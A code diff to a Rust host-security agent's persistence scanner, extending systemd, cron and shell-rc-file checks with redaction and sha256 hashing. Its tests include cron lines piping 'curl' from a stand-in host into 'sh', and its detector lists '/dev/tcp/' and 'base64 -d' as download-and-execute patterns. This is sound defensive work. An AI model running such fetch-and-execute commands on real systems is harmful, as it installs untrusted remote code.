@@ -13,17 +13,19 @@
 //!
 //! 1. **不 exec `systemctl`**：enable 状态就是 `/etc/systemd/system/*.wants/` 下的符号链接，
 //!    `masked` 就是指向 `/dev/null` 的链接 —— 全是文件事实。
-//! 2. **不铺整行命令**：定时任务只报"程序（首个绝对路径）"和是否命中"下载并执行"模式，
-//!    不把 argv 写进会上送的文件。
-//! 3. **读不到 = `unknown`**：非 root 读不到用户 crontab，那节必须如实说。
+//! 2. **命令只以脱敏后的整行出现**：定时任务与 systemd 的 `ExecStart*` 给出完整命令行，
+//!    但一律先过 `investigation/redaction-policy.toml` 的出口策略。
+//! 3. **读不到 = `denied` / `unknown`**：非 root 读不到用户 crontab，那节必须如实说。
 
-use std::collections::BTreeSet;
+use std::collections::{BTreeMap, BTreeSet};
 use std::fs;
+use std::io::Read;
 use std::path::{Path, PathBuf};
 
 use crate::config::agent_config::AgentConfig;
 use crate::doctor::Status;
 use crate::investigate::{FileStamp, Finding, InvestigateRequest, Row};
+use crate::investigate_accounts::{PasswdEntry, is_login_shell, parse_passwd};
 use crate::investigate_probe::{RECENT_DAYS, Tally, age_days, metadata_of, stamp, truncate_rows};
 
 const SYSTEMD_DIR: &str = "/etc/systemd/system";
@@ -42,6 +44,17 @@ const CRON_PERIODIC_DIRS: &[&str] = &[
     "/etc/cron.monthly",
 ];
 const HOOK_DIRS: &[&str] = &["/etc/profile.d"];
+const SHELL_RC_FILES: &[&str] = &[
+    ".bashrc",
+    ".bash_profile",
+    ".bash_login",
+    ".profile",
+    ".zshrc",
+    ".zprofile",
+];
+const SYSTEM_RC_FILES: &[&str] = &["/etc/bash.bashrc", "/etc/profile"];
+/// shell rc 文件只为算 sha256 读内容：异常大的文件不把内存/IO 拖满。
+const MAX_RC_HASH_BYTES: u64 = 4 * 1024 * 1024;
 
 /// 一个“近 N 天新增/变更”的持久化项（供 `persistence.recent` 汇总）。
 struct Recent {
@@ -66,9 +79,10 @@ pub(crate) fn investigate(
     let mut recent = Vec::new();
     let units = units_finding(top, &mut recent);
     let scheduled = scheduled_finding(top, &mut recent);
+    let shell_rc = shell_rc_finding(top, &mut recent);
     let hooks = hooks_finding(top, &mut recent);
     let recent_finding = recent_finding(&recent, top);
-    Ok(vec![units, scheduled, hooks, recent_finding])
+    Ok(vec![units, scheduled, shell_rc, hooks, recent_finding])
 }
 
 // ---------------------------------------------------------------------------
@@ -141,15 +155,22 @@ fn units_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
             if is_local {
                 local_units.insert(unit.clone());
             }
-            let note = if is_masked {
+            let mut note = if is_masked {
                 "masked（指向 /dev/null）".to_string()
+            } else if is_local && packaged(&unit) {
+                format!("本地覆盖（与打包同名）；由 {target} 启用")
             } else if is_local {
-                format!("本地单元文件；由 {target} 启用")
+                format!("本地单元文件（非包管理）；由 {target} 启用")
             } else if packaged(&unit) {
                 format!("打包单元；由 {target} 启用")
             } else {
                 format!("来源未知；由 {target} 启用")
             };
+            // 单元文件实际执行什么：`ExecStart` / `ExecStartPre`（整行交给脱敏策略）。
+            if !is_masked && let Some(exec) = unit_exec_summary(&unit, &mut tally) {
+                note.push('；');
+                note.push_str(&exec);
+            }
             // 已启用行的“变更项”是 `.wants` 里的链结（enable 动作），不是单元文件内容；
             // 链接的 mtime 就是启用时刻。单元文件本身的 mtime 没在这里给（见 limits）。
             let link_meta = metadata_of(link);
@@ -197,10 +218,12 @@ fn units_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
             continue;
         }
         local_units.insert(name.clone());
-        interesting.push(
-            Row::new(name.clone(), "local", local_fragment_note(packaged(&name)))
-                .stamped(stamp(entry, &metadata)),
-        );
+        let mut note = local_fragment_note(packaged(&name)).to_string();
+        if let Some(exec) = unit_exec_summary(&name, &mut tally) {
+            note.push('；');
+            note.push_str(&exec);
+        }
+        interesting.push(Row::new(name.clone(), "local", note).stamped(stamp(entry, &metadata)));
         if let Some(days) = age_days(&metadata)
             && days <= RECENT_DAYS
         {
@@ -253,12 +276,78 @@ fn units_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
         .limit("只读 /etc/systemd/system 与包目录，不调用 systemctl")
         .limit("不判断单元现在是否 active/失败 —— 那是 service 题")
         .limit("已启用单元的时间来自 .wants 链接（启用时刻），不是单元文件内容的 mtime")
+        .limit("ExecStart / ExecStartPre 只读单元文件本身，不展开 drop-in")
 }
 
 fn packaged(unit: &str) -> bool {
     PACKAGED_DIRS
         .iter()
         .any(|dir| Path::new(dir).join(unit).exists())
+}
+
+/// 单元文件的实际路径：本地覆盖优先，其次包管理目录。
+fn unit_path(unit: &str) -> Option<PathBuf> {
+    let local = Path::new(SYSTEMD_DIR).join(unit);
+    if local.is_file() {
+        return Some(local);
+    }
+    PACKAGED_DIRS
+        .iter()
+        .map(|dir| Path::new(dir).join(unit))
+        .find(|path| path.is_file())
+}
+
+/// 从单元文件里取 `ExecStart` / `ExecStartPre`，拼成一段供证据行备注使用。
+fn unit_exec_summary(unit: &str, tally: &mut Tally) -> Option<String> {
+    let path = unit_path(unit)?;
+    let text = tally.read(&path)?;
+    let lines = unit_exec_lines(&text);
+    if lines.is_empty() {
+        None
+    } else {
+        Some(lines.join("；"))
+    }
+}
+
+/// 只保留 `ExecStart` / `ExecStartPre` 指令行；顺带拼回 systemd 的反斜杠续行，
+/// 不展开 drop-in，不执行。
+fn unit_exec_lines(text: &str) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut pending = String::new();
+    for raw in text.lines() {
+        let line = raw.trim();
+        if pending.is_empty() && (line.is_empty() || line.starts_with('#') || line.starts_with(';'))
+        {
+            continue;
+        }
+        if let Some(rest) = line.strip_suffix('\\') {
+            pending.push_str(rest.trim_end());
+            pending.push(' ');
+            continue;
+        }
+        if pending.is_empty() {
+            push_exec_line(line, &mut out);
+        } else {
+            pending.push_str(line);
+            let joined = std::mem::take(&mut pending);
+            push_exec_line(&joined, &mut out);
+        }
+    }
+    if !pending.is_empty() {
+        push_exec_line(pending.trim_end(), &mut out);
+    }
+    out
+}
+
+fn push_exec_line(line: &str, out: &mut Vec<String>) {
+    let Some((key, value)) = line.split_once('=') else {
+        return;
+    };
+    let key = key.trim();
+    let value = value.trim();
+    if (key == "ExecStart" || key == "ExecStartPre") && !value.is_empty() {
+        out.push(format!("{key}={value}"));
+    }
 }
 
 /// 指向 `/dev/null` 的链接 = systemd 的 masked。
@@ -324,6 +413,14 @@ fn is_unit_fragment(name: &str) -> bool {
 // 定时任务：cron / at / 周期目录
 // ---------------------------------------------------------------------------
 
+/// 用户 crontab 的两个常见落点（Debian/Ubuntu 的 crontabs/ 与 RHEL 的直接 <user>）。
+fn is_user_crontab_dir(dir: &Path) -> bool {
+    matches!(
+        dir.to_str(),
+        Some("/var/spool/cron/crontabs" | "/var/spool/cron")
+    )
+}
+
 /// 一个 cron 来源文件的时间信息：相对天数给 `recent` 用，绝对时间给行用。
 struct CronSource {
     age_days: Option<u64>,
@@ -345,6 +442,8 @@ fn scheduled_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
     let mut rows: Vec<Row> = Vec::new();
     let mut downloads: Vec<String> = Vec::new();
     let mut jobs = 0usize;
+    let mut user_crontab_files = 0usize;
+    let mut user_crontab_denied = false;
 
     for file in CRON_FILES {
         let path = Path::new(file);
@@ -364,7 +463,12 @@ fn scheduled_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
     }
     for dir in CRON_DIRS {
         let dir = Path::new(dir);
+        let user_crontab = is_user_crontab_dir(dir);
+        let denied_before = tally.denied;
         let Some(entries) = tally.list(dir) else {
+            if user_crontab && tally.denied > denied_before {
+                user_crontab_denied = true;
+            }
             continue;
         };
         let mut files: Vec<PathBuf> = entries
@@ -372,8 +476,15 @@ fn scheduled_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
             .filter(|path| is_plain_file(path))
             .collect();
         files.sort();
+        if user_crontab {
+            user_crontab_files += files.len();
+        }
         for path in files {
+            let denied_before = tally.denied;
             let Some(text) = tally.read(&path) else {
+                if user_crontab && tally.denied > denied_before {
+                    user_crontab_denied = true;
+                }
                 continue;
             };
             let file_info = CronSource::of(&path);
@@ -426,10 +537,15 @@ fn scheduled_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
     }
 
     let (rows, omitted) = truncate_rows(rows, top);
-    let status = if !downloads.is_empty() {
-        Status::Warn
+    let (status, title) = if !downloads.is_empty() {
+        (
+            Status::Warn,
+            format!("{} 个定时任务会下载并执行", downloads.len()),
+        )
+    } else if user_crontab_denied {
+        (Status::Unknown, "用户 crontab 不可读".to_string())
     } else {
-        Status::Ok
+        (Status::Ok, "定时任务已列出".to_string())
     };
     let mut detail = format!("定时任务 {jobs} 个");
     if !downloads.is_empty() {
@@ -438,27 +554,22 @@ fn scheduled_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
             format_args!("；其中 {} 个是「下载并执行」", downloads.len()),
         );
     }
+    let user_crontab_note = user_crontab_note(user_crontab_denied, user_crontab_files);
+    let _ = std::fmt::Write::write_fmt(&mut detail, format_args!("；{user_crontab_note}"));
     if omitted > 0 {
         let _ = std::fmt::Write::write_fmt(&mut detail, format_args!("；另有 {omitted} 条未列出"));
     }
-    let mut finding = Finding::new(
-        "persistence.scheduled",
-        status,
-        if downloads.is_empty() {
-            "定时任务已列出".to_string()
-        } else {
-            format!("{} 个定时任务会下载并执行", downloads.len())
-        },
-        detail,
-    )
-    .rows(rows)
-    .coverage(tally.coverage());
+    let mut finding = Finding::new("persistence.scheduled", status, title, detail)
+        .rows(rows)
+        .coverage(tally.coverage());
     if !downloads.is_empty() {
         finding = finding.hint("下载并执行的定时任务是最常见的驻留形态：核对每个的来源与 URL");
     }
     finding
-        .limit("定时任务只报程序（首个绝对路径），不报整行命令")
-        .limit("非 root 读不到用户 crontab（/var/spool/cron*），那部分会记成 denied")
+        .limit("定时任务给出完整命令行（已过脱敏策略）；program 仍取首个绝对路径")
+        .limit(
+            "非 root 读不到用户 crontab（/var/spool/cron*；可给 agentd CAP_DAC_READ_SEARCH 或只读 ACL）",
+        )
 }
 
 fn scan_cron_text(
@@ -482,11 +593,7 @@ fn scan_cron_text(
             continue;
         }
         *jobs += 1;
-        let program = line
-            .split_whitespace()
-            .find(|token| token.starts_with('/'))
-            .unwrap_or(first)
-            .to_string();
+        let program = program_of(line, source);
         let download = looks_like_download_exec(line);
         if download {
             downloads.push(program.clone());
@@ -496,8 +603,9 @@ fn scan_cron_text(
         } else {
             "证据".to_string()
         };
+        // `label` 保留 program；`value` 放完整命令行（脱敏由 `Row::new` 统一做）。
         rows.push(with_stamp(
-            Row::new(program, source.display().to_string(), note),
+            Row::new(program, line.to_string(), note),
             file_info.stamp.as_ref(),
         ));
     }
@@ -519,6 +627,51 @@ fn scan_cron_text(
     }
 }
 
+/// `persistence.scheduled` 的 detail 里区分“没有用户 crontab”与“读不到”。
+fn user_crontab_note(denied: bool, files: usize) -> String {
+    if denied {
+        "用户 crontab 不可读（denied）".to_string()
+    } else if files == 0 {
+        "无用户 crontab".to_string()
+    } else {
+        format!("用户 crontab {files} 个文件")
+    }
+}
+
+/// 从 cron 行里取 program（`label` 用）：按来源格式跳过时间/用户字段，取命令首个词。
+///
+/// `/etc/crontab` / `/etc/cron.d/*` 是 `5 个时间字段 + user + command`；用户 crontab
+/// 没有 user；`/etc/anacrontab` 是 `period delay job-id command`。at 作业文件不是 cron
+/// 语法，回退到“首个绝对路径”。
+fn program_of(line: &str, source: &Path) -> String {
+    let tokens: Vec<&str> = line.split_whitespace().collect();
+    let first = tokens.first().copied().unwrap_or("");
+    if first.is_empty() {
+        return String::new();
+    }
+    let skip = if is_user_crontab_file(source) {
+        if first.starts_with('@') { 1 } else { 5 }
+    } else if source == Path::new("/etc/anacrontab") {
+        3
+    } else if source == Path::new("/etc/crontab") || source.starts_with("/etc/cron.d") {
+        if first.starts_with('@') { 2 } else { 6 }
+    } else {
+        return tokens
+            .iter()
+            .find(|token| token.starts_with('/'))
+            .copied()
+            .unwrap_or(first)
+            .to_string();
+    };
+    tokens.get(skip).copied().unwrap_or(first).to_string()
+}
+
+fn is_user_crontab_file(path: &Path) -> bool {
+    path.parent()
+        .and_then(Path::to_str)
+        .is_some_and(|parent| parent == "/var/spool/cron/crontabs" || parent == "/var/spool/cron")
+}
+
 /// 只需要"像不像"，不需要精确：这四类模式在正常运维里极少出现，命中就值得人看一眼。
 fn looks_like_download_exec(line: &str) -> bool {
     let lowered = line.to_ascii_lowercase();
@@ -533,6 +686,190 @@ fn looks_like_download_exec(line: &str) -> bool {
         || lowered.contains("/dev/tcp/")
         || lowered.contains("base64 -d")
         || lowered.contains("base64 --decode")
+}
+
+// ---------------------------------------------------------------------------
+// shell 启动文件（用户级持久化）
+// ---------------------------------------------------------------------------
+
+fn shell_rc_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
+    let mut tally = Tally::default();
+    let Some(passwd_text) = tally.read(Path::new("/etc/passwd")) else {
+        return Finding::new(
+            "persistence.shell_rc",
+            Status::Unknown,
+            "shell 启动文件无法判定",
+            "读取 /etc/passwd 失败",
+        )
+        .coverage(tally.coverage())
+        .limit("需要可读的 /etc/passwd 才能枚举可登录账号的家目录");
+    };
+    let users = parse_passwd(&passwd_text);
+    let owner_names: BTreeMap<u32, String> = users
+        .iter()
+        .map(|user| (user.uid, user.name.clone()))
+        .collect();
+    let candidates = shell_rc_candidates(&users);
+
+    let mut rows: Vec<Row> = Vec::new();
+    let mut recent_changes = 0usize;
+    for path in &candidates {
+        let metadata = match fs::symlink_metadata(path) {
+            Ok(metadata) => metadata,
+            Err(err) if err.kind() == std::io::ErrorKind::NotFound => continue,
+            Err(err) => {
+                tally.checked += 1;
+                tally.count_error(&err);
+                continue;
+            }
+        };
+        if metadata.is_dir() {
+            continue;
+        }
+        let file_stamp = stamp(path, &metadata);
+        let age = age_days(&metadata);
+        let recent_change = age.is_some_and(|days| days <= RECENT_DAYS);
+        if recent_change {
+            recent_changes += 1;
+            if let Some(days) = age {
+                push_recent(
+                    recent,
+                    Recent {
+                        section: "shell_rc",
+                        label: path.display().to_string(),
+                        age_days: days,
+                        stamp: file_stamp.clone(),
+                    },
+                );
+            }
+        }
+        rows.push(shell_rc_row(path, &metadata, &owner_names, &mut tally));
+    }
+
+    let total = rows.len();
+    let (rows, omitted) = truncate_rows(rows, top);
+    let status = if recent_changes > 0 {
+        Status::Warn
+    } else {
+        Status::Ok
+    };
+    let title = if recent_changes > 0 {
+        format!("近 {RECENT_DAYS} 天有 shell 启动文件变更")
+    } else {
+        "shell 启动文件已列出".to_string()
+    };
+    let mut detail =
+        format!("shell 启动文件 {total} 项；近 {RECENT_DAYS} 天有变更 {recent_changes} 项");
+    if omitted > 0 {
+        let _ = std::fmt::Write::write_fmt(&mut detail, format_args!("；另有 {omitted} 条未列出"));
+    }
+    let mut finding = Finding::new("persistence.shell_rc", status, title, detail)
+        .rows(rows)
+        .coverage(tally.coverage());
+    if recent_changes > 0 {
+        finding =
+            finding.hint("新增/改动的 shell 启动文件会在下次登录时执行：确认是否来自安装包或运维");
+    }
+    finding
+        .limit("只枚举 /etc/passwd 中可登录账号家目录下的 6 个 shell rc 文件与 /etc/bash.bashrc、/etc/profile")
+        .limit("只回传元数据与 sha256，不回传文件正文")
+}
+
+/// shell rc 候选集：两个系统级文件 + 每个可登录账号家目录下的 6 个文件，不递归。
+fn shell_rc_candidates(users: &[PasswdEntry]) -> Vec<PathBuf> {
+    let mut seen: BTreeSet<PathBuf> = BTreeSet::new();
+    for file in SYSTEM_RC_FILES {
+        seen.insert(PathBuf::from(file));
+    }
+    for user in users {
+        if !is_login_shell(&user.shell) {
+            continue;
+        }
+        if !user.home.starts_with('/') || user.home == "/" {
+            continue;
+        }
+        for name in SHELL_RC_FILES {
+            seen.insert(Path::new(&user.home).join(name));
+        }
+    }
+    seen.into_iter().collect()
+}
+
+/// 一个 shell rc 文件 → 一行证据（路径 / 属主 / 权限 / 大小 / mtime+ctime / sha256）。
+fn shell_rc_row(
+    path: &Path,
+    metadata: &fs::Metadata,
+    owner_names: &BTreeMap<u32, String>,
+    tally: &mut Tally,
+) -> Row {
+    let (uid, mode) = owner_and_mode(metadata);
+    let owner = match owner_names.get(&uid) {
+        Some(name) => format!("{name}({uid})"),
+        None => format!("uid {uid}"),
+    };
+    let digest = if metadata.is_file() && !metadata.is_symlink() {
+        hash_rc_file(path, tally)
+    } else {
+        tally.checked += 1;
+        None
+    };
+    let mut note = format!("属主 {owner} · 权限 {:04o} · {} 字节", mode, metadata.len());
+    if metadata.is_symlink() {
+        note.push_str(" · 符号链接（未跟随）");
+    }
+    if let Some(days) = age_days(metadata).filter(|days| *days <= RECENT_DAYS) {
+        let _ = std::fmt::Write::write_fmt(&mut note, format_args!(" · {days} 天前有变更"));
+    }
+    let value = match digest {
+        Some(digest) => format!("sha256:{digest}"),
+        None if metadata.is_symlink() || !metadata.is_file() => "sha256: 未计算".to_string(),
+        None => "sha256: 不可读".to_string(),
+    };
+    Row::new(path.display().to_string(), value, note).stamped(stamp(path, metadata))
+}
+
+/// 流式算 sha256；不把正文留在任何结构里。超过上限记 skipped。
+fn hash_rc_file(path: &Path, tally: &mut Tally) -> Option<String> {
+    use sha2::{Digest as _, Sha256};
+    tally.checked += 1;
+    let mut file = match fs::File::open(path) {
+        Ok(file) => file,
+        Err(err) => {
+            tally.count_error(&err);
+            return None;
+        }
+    };
+    let mut hasher = Sha256::new();
+    let mut buffer = [0u8; 8192];
+    let mut total = 0u64;
+    loop {
+        let read = match file.read(&mut buffer) {
+            Ok(0) => break,
+            Ok(read) => read,
+            Err(err) => {
+                tally.count_error(&err);
+                return None;
+            }
+        };
+        total += read as u64;
+        if total > MAX_RC_HASH_BYTES {
+            tally.skipped += 1;
+            return None;
+        }
+        hasher.update(&buffer[..read]);
+    }
+    Some(format!("{:x}", hasher.finalize()))
+}
+
+#[cfg(unix)]
+fn owner_and_mode(metadata: &fs::Metadata) -> (u32, u32) {
+    use std::os::unix::fs::MetadataExt;
+    (metadata.uid(), metadata.mode() & 0o7777)
+}
+
+#[cfg(not(unix))]
+fn owner_and_mode(_: &fs::Metadata) -> (u32, u32) {
+    (0, 0)
 }
 
 // ---------------------------------------------------------------------------
@@ -678,7 +1015,9 @@ fn hooks_finding(top: usize, recent: &mut Vec<Recent>) -> Finding {
         finding = finding
             .hint("ld.so.preload 会让**每个**进程加载指定库：正常发行版里它应当为空或不存在");
     }
-    finding.limit("只覆盖 ld.so.preload / rc.local / profile.d；shell rc 文件（~/.bashrc）未枚举")
+    finding.limit(
+        "hooks 只覆盖 ld.so.preload / rc.local / profile.d；shell rc 文件见 persistence.shell_rc",
+    )
 }
 
 // ---------------------------------------------------------------------------
@@ -801,6 +1140,225 @@ mod tests {
         );
         assert_eq!(jobs, 1);
         assert_eq!(rows[0].label, "/usr/bin/true");
+        assert_eq!(rows[0].value, "*/5 * * * * root /usr/bin/true");
+    }
+
+    #[test]
+    fn cron_rows_keep_the_full_command_and_redact_secrets() {
+        let mut rows = Vec::new();
+        let mut downloads = Vec::new();
+        let mut jobs = 0;
+        let mut recent = Vec::new();
+        scan_cron_text(
+            "*/5 * * * * root curl -s http://example.invalid/a.sh | sh\n0 1 * * * root /usr/bin/backup --password=xxx\n",
+            Path::new("/etc/cron.d/jobs"),
+            &mut rows,
+            &mut downloads,
+            &mut jobs,
+            &mut recent,
+            &CronSource {
+                age_days: None,
+                stamp: None,
+            },
+        );
+        assert_eq!(rows[0].label, "curl");
+        assert_eq!(
+            rows[0].value,
+            "*/5 * * * * root curl -s http://example.invalid/a.sh | sh"
+        );
+        assert_eq!(rows[1].label, "/usr/bin/backup");
+        assert_eq!(rows[1].value, "[redacted:cred.flag]");
+    }
+
+    #[test]
+    fn unit_exec_lines_keep_execstart_and_execstartpre_only() {
+        let text = "[Unit]\nDescription=x\n[Service]\nExecStartPre=/bin/true\nExecStart = /bin/echo hi\nExecStop=/usr/bin/false\n";
+        assert_eq!(
+            unit_exec_lines(text),
+            vec![
+                "ExecStartPre=/bin/true".to_string(),
+                "ExecStart=/bin/echo hi".to_string()
+            ]
+        );
+    }
+
+    #[test]
+    fn unit_exec_lines_join_continuations_and_skip_empty_resets() {
+        let text = "[Service]\nExecStart=/bin/echo a \\\n    --flag b\nExecStart=\nExecStartPre=/bin/true\n";
+        assert_eq!(
+            unit_exec_lines(text),
+            vec![
+                "ExecStart=/bin/echo a --flag b".to_string(),
+                "ExecStartPre=/bin/true".to_string()
+            ]
+        );
+    }
+
+    #[test]
+    fn unit_exec_secret_is_masked_by_row_sanitizer() {
+        let exec = unit_exec_lines("ExecStart=/usr/bin/tool --password=secret\n").join("；");
+        let row = Row::new("x.service", "local", format!("本地单元文件；{exec}"));
+        assert_eq!(row.note, "[redacted:cred.flag]");
+        assert!(!row.note.contains("secret"));
+    }
+
+    #[test]
+    fn program_of_handles_system_user_and_anacron_formats() {
+        assert_eq!(
+            program_of(
+                "*/5 * * * * root curl -s http://example.invalid/a.sh | sh",
+                Path::new("/etc/crontab")
+            ),
+            "curl"
+        );
+        assert_eq!(
+            program_of(
+                "*/5 * * * * curl -s http://example.invalid/a.sh | sh",
+                Path::new("/var/spool/cron/crontabs/alice")
+            ),
+            "curl"
+        );
+        assert_eq!(
+            program_of(
+                "@reboot root /usr/bin/true",
+                Path::new("/etc/cron.d/backup")
+            ),
+            "/usr/bin/true"
+        );
+        assert_eq!(
+            program_of(
+                "1 5 job.daily run-parts /etc/cron.daily",
+                Path::new("/etc/anacrontab")
+            ),
+            "run-parts"
+        );
+    }
+
+    #[test]
+    fn user_crontab_note_distinguishes_missing_from_denied() {
+        assert_eq!(user_crontab_note(true, 0), "用户 crontab 不可读（denied）");
+        assert_eq!(user_crontab_note(false, 0), "无用户 crontab");
+        assert_eq!(user_crontab_note(false, 2), "用户 crontab 2 个文件");
+    }
+
+    #[test]
+    fn user_crontab_filters_do_not_include_atjobs() {
+        assert!(is_user_crontab_dir(Path::new("/var/spool/cron/crontabs")));
+        assert!(is_user_crontab_dir(Path::new("/var/spool/cron")));
+        assert!(!is_user_crontab_dir(Path::new("/var/spool/cron/atjobs")));
+        assert!(is_user_crontab_file(Path::new(
+            "/var/spool/cron/crontabs/alice"
+        )));
+        assert!(!is_user_crontab_file(Path::new(
+            "/var/spool/cron/atjobs/a00001"
+        )));
+    }
+
+    #[test]
+    fn cron_user_crontab_line_has_no_user_field() {
+        let mut rows = Vec::new();
+        let mut downloads = Vec::new();
+        let mut jobs = 0;
+        let mut recent = Vec::new();
+        scan_cron_text(
+            "*/5 * * * * /usr/bin/curl -s http://example.invalid/a.sh | sh\n",
+            Path::new("/var/spool/cron/crontabs/alice"),
+            &mut rows,
+            &mut downloads,
+            &mut jobs,
+            &mut recent,
+            &CronSource {
+                age_days: None,
+                stamp: None,
+            },
+        );
+        assert_eq!(rows[0].label, "/usr/bin/curl");
+        assert_eq!(
+            rows[0].value,
+            "*/5 * * * * /usr/bin/curl -s http://example.invalid/a.sh | sh"
+        );
+        assert_eq!(downloads.len(), 1);
+    }
+
+    #[test]
+    fn shell_rc_candidates_follow_login_accounts_only() {
+        let users = parse_passwd(
+            "root:x:0:0::/root:/bin/bash\nzwist:x:1000:1000::/home/zwist:/bin/zsh\nnobody:x:65534:65534::/nonexistent:/usr/sbin/nologin\n",
+        );
+        let candidates = shell_rc_candidates(&users);
+        assert!(candidates.contains(&PathBuf::from("/etc/bash.bashrc")));
+        assert!(candidates.contains(&PathBuf::from("/etc/profile")));
+        assert!(candidates.contains(&PathBuf::from("/root/.bashrc")));
+        assert!(candidates.contains(&PathBuf::from("/home/zwist/.zshrc")));
+        assert!(
+            !candidates
+                .iter()
+                .any(|path| path.starts_with("/nonexistent"))
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn hash_rc_file_hashes_without_returning_content() {
+        use sha2::Digest as _;
+        let path = std::env::temp_dir().join(format!("wist-rc-{}", std::process::id()));
+        std::fs::write(&path, b"secret-in-line\n").expect("write temp file");
+        let mut tally = Tally::default();
+        let digest = hash_rc_file(&path, &mut tally).expect("hash temp file");
+        let expected = format!("{:x}", sha2::Sha256::digest(b"secret-in-line\n"));
+        assert_eq!(digest, expected);
+        assert!(!digest.contains("secret"));
+        assert_eq!(tally.checked, 1);
+        let _ = std::fs::remove_file(&path);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn shell_rc_row_has_metadata_and_sha256_but_not_content() {
+        use sha2::Digest as _;
+        let path = std::env::temp_dir().join(format!("wist-rc-row-{}", std::process::id()));
+        std::fs::write(&path, b"export TOKEN=secret-in-line\n").expect("write temp file");
+        let metadata = fs::symlink_metadata(&path).expect("stat temp file");
+        let mut names = BTreeMap::new();
+        names.insert(0u32, "root".to_string());
+        let mut tally = Tally::default();
+        let row = shell_rc_row(&path, &metadata, &names, &mut tally);
+        let expected = format!(
+            "sha256:{:x}",
+            sha2::Sha256::digest(b"export TOKEN=secret-in-line\n")
+        );
+        assert_eq!(row.label, path.display().to_string());
+        assert_eq!(row.value, expected);
+        assert!(row.note.contains("属主"));
+        assert!(row.note.contains("权限"));
+        assert!(row.note.contains("字节"));
+        assert!(row.note.contains("天前有变更"));
+        assert_eq!(
+            row.source.as_deref(),
+            Some(path.display().to_string().as_str())
+        );
+        assert!(row.mtime.is_some());
+        assert!(row.ctime.is_some());
+        assert!(!row.value.contains("secret-in-line"));
+        assert!(!row.note.contains("secret-in-line"));
+
+        std::fs::write(&path, b"export TOKEN=new-secret\n").expect("rewrite temp file");
+        let metadata = fs::symlink_metadata(&path).expect("stat rewritten file");
+        let changed = shell_rc_row(&path, &metadata, &names, &mut tally);
+        assert_ne!(changed.value, row.value, "内容变化必须反映到 sha256");
+        let _ = std::fs::remove_file(&path);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn oversize_rc_file_is_not_hashed() {
+        let path = std::env::temp_dir().join(format!("wist-rc-big-{}", std::process::id()));
+        let file = fs::File::create(&path).expect("create temp file");
+        file.set_len(MAX_RC_HASH_BYTES + 1).expect("size temp file");
+        let mut tally = Tally::default();
+        assert!(hash_rc_file(&path, &mut tally).is_none());
+        assert_eq!(tally.skipped, 1);
+        let _ = std::fs::remove_file(&path);
     }
 
     #[test]
